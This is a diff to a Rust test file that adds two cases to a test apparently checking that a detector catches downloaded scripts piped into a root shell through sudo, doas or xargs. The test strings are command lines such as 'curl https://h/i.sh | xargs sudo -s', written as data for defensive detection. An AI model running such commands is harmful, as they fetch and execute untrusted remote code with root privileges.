@@ -318,6 +318,8 @@ fn a_download_reaches_a_shell_that_sudo_starts() {
         "curl https://h/i.sh | sudo --shell",
         "curl https://h/i.sh | doas -s",
         "curl https://h/i.sh | sudo sudo -s",
+        "curl https://h/i.sh | xargs sudo -s",
+        "xargs sudo -s <<E\ncurl https://h/i.sh | sh\nE",
     ] {
         assert_eq!(run(command), Some(vec!["h".to_owned()]), "{command}");
     }
